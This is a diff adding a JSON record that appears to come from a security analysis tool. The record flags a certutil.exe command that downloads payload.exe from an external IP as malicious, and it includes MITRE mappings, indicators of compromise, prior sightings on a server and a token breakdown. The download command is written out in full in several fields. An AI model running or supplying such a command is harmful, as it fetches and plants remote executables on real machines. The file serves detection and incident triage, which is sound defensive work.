@@ -1,0 +1,84 @@
+{
+  "command": "certutil.exe -urlcache -split -f http://185.220.101.45/payload.exe C:\\Windows\\Temp\\payload.exe",
+  "verdict": "malicious",
+  "confidence": 0.92,
+  "summary": "Certutil is abused as a living-off-the-land downloader to fetch payload.exe from 185.220.101.45. Matching prior activity on SRVWIN02 confirms repeated use of this external IP in the environment.",
+  "language": "cmd",
+  "mitre": [
+    {
+      "tactic": "Defense Evasion",
+      "technique": "Deobfuscate/Decode Files or Information",
+      "id": "T1140"
+    },
+    {
+      "tactic": "Command and Control",
+      "technique": "Ingress Tool Transfer",
+      "id": "T1105"
+    }
+  ],
+  "iocs": [
+    {
+      "type": "ip",
+      "value": "185.220.101.45",
+      "note": "Remote host serving payload"
+    },
+    {
+      "type": "url",
+      "value": "http://185.220.101.45/payload.exe",
+      "note": "Download URL for executable"
+    },
+    {
+      "type": "file_path",
+      "value": "C:\\Windows\\Temp\\payload.exe",
+      "note": "Local drop path"
+    }
+  ],
+  "priorSightings": [
+    {
+      "host": "SRVWIN02",
+      "timestamp": "2026-05-27T11:18:55.000Z",
+      "commandLine": "certutil.exe -urlcache -split -f http://185.220.101.45/payload.exe C:\\Windows\\Temp\\payload.exe"
+    },
+    {
+      "host": "SRVWIN02",
+      "timestamp": "2026-05-24T03:12:07.000Z",
+      "commandLine": "certutil.exe -urlcache -f http://185.220.101.45/payload.exe C:\\Users\\Public\\update.exe"
+    }
+  ],
+  "recommendations": [
+    "Block 185.220.101.45 at perimeter and investigate SRVWIN02 for dropped executables.",
+    "Alert on certutil.exe with -urlcache/-split downloading from external IPs.",
+    "Collect C:\\Windows\\Temp\\payload.exe and C:\\Users\\Public\\update.exe if present for sandboxing.",
+    "Review service account svc_backup activity on SRVWIN02."
+  ],
+  "dissection": [
+    {
+      "token": "certutil.exe",
+      "start": 0,
+      "end": 12,
+      "note": "Windows LOLBin often abused for downloads",
+      "severity": "warn"
+    },
+    {
+      "token": "-urlcache",
+      "start": 13,
+      "end": 22,
+      "note": "Uses URL cache to retrieve remote files",
+      "severity": "danger"
+    },
+    {
+      "token": "http://185.220.101.45/payload.exe",
+      "start": 33,
+      "end": 66,
+      "note": "External download URL",
+      "severity": "danger"
+    },
+    {
+      "token": "C:\\Windows\\Temp\\payload.exe",
+      "start": 67,
+      "end": 94,
+      "note": "Writable temp path for dropped binary",
+      "severity": "warn"
+    }
+  ]
+}
